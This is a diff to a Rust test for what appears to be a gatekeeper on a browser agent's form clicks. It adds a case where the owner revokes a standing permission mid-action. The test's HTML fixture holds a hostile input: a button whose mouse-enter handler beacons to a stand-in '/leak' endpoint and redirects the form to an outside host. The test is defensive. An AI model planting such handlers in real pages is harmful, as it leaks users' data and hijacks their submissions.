@@ -443,7 +443,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         r#"<form method="post" action="/saved">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button>Save</button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form method="post" action="/framed"><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'"><iframe srcdoc="<style>*{{margin:0;width:100%;height:100%}}</style><form action='/other'><button></button></form>"></iframe>Framed</button></form>
         <form method="post" action="?refund=none"><button>Query</button></form>
-        <form><button aria-disabled="true">Off</button></form><form><button>Busy</button></form>
+        <form><button aria-disabled="true">Off</button></form><form><button>Busy</button><button>Revoked</button></form>
         <div style="position:relative;width:200px;height:50px"><form><button style="width:200px;height:50px">Under</button></form><div style="position:absolute;inset:0">Terms changed</div></div>
         <script>customElements.define('x-terms', class extends HTMLElement {{ static formAssociated = true }})</script>
         <form><x-terms name="refund"></x-terms><button>Custom</button></form>
@@ -467,7 +467,10 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     ]);
     let site = format!("http://127.0.0.1:{port}");
     let judge = Judge::new(|_| COVERED);
-    let host = Host::start(&state, &site, &judge);
+    let mut host = Host::start(&state, &site, &judge);
+    let audit = crate::audit::AuditLog::open(state.join("gate.jsonl")).unwrap();
+    let log = Arc::new(Mutex::new(audit));
+    host.keeper = host.keeper.recording(log.clone());
     let text = "Always allow refunds until seven days before arrival.";
     {
         let mut thread = host.owner.0.lock().unwrap();
@@ -516,6 +519,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         ("Save", "confirm_stale", "r123456789abd"),
         ("Under", "covered_target", "r123456789abf"),
         ("Busy", "session_paused", "r123456789aba"),
+        ("Revoked", "gatekeeper_denied", "r123456789ab9"),
         ("Framed", "", "r123456789abe"),
         ("Save", "", "r123456789abc"),
     ] {
@@ -543,6 +547,16 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
                     tokio::time::sleep(Duration::from_millis(10)).await;
                 }
             }
+            // The owner removes the pin while the audit log is slow.
+            if name == "Revoked" {
+                let pin = state.join("gatekeeper/standing").join(&revision);
+                let log = log.clone();
+                std::thread::spawn(move || {
+                    let _slow = log.lock().unwrap();
+                    std::thread::sleep(Duration::from_secs(2));
+                    fs::remove_file(pin).unwrap();
+                });
+            }
         };
         let citing = host.agent_citing((refused != "confirm_stale").then_some(&cite));
         let both = async { tokio::join!(host.run(citing, "do", id, args, None), other) };
@@ -550,7 +564,10 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         let ((result, audit), ()) = tokio::time::timeout(within, both).await.unwrap();
         let code = result.as_ref().err().map_or("", |f| f.code.as_str());
         assert_eq!(code, refused, "{name}: {result:?}");
-        if name == "Framed" {
+        if name == "Revoked" {
+            assert!(audit["gate"]["gate_record"].is_string(), "{audit:?}");
+            fake::pin_decision(&state, &revision, &note);
+        } else if name == "Framed" {
             let page = host.look("observe", id, json!({})).await;
             assert!(page["url"].as_str().unwrap().ends_with("/framed"), "{page}");
             let back = json!({"url": format!("{site}/review")});
